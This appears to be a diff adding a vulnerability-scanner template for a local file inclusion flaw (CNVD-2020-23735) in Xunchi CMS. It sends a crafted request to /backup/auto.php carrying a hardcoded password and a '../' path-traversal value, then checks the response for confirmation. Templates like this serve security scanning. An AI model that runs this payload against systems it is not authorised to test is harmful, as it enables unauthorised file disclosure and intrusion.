@@ -1,0 +1,24 @@
+id: CNVD-2020-23735
+info:
+  name: Xxunchi CMS - Local File Inclusion
+  severity: high
+  tags:
+  - cnvd
+  - cnvd2020
+  - xunchi
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/backup/auto.php?password=NzbwpQSdbY06Dngnoteo2wdgiekm7j4N&path=../backup/auto.php'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - NzbwpQSdbY06Dngnoteo2wdgiekm7j4Ndisplay_errors
+  - type: status
+    status:
+    - 200
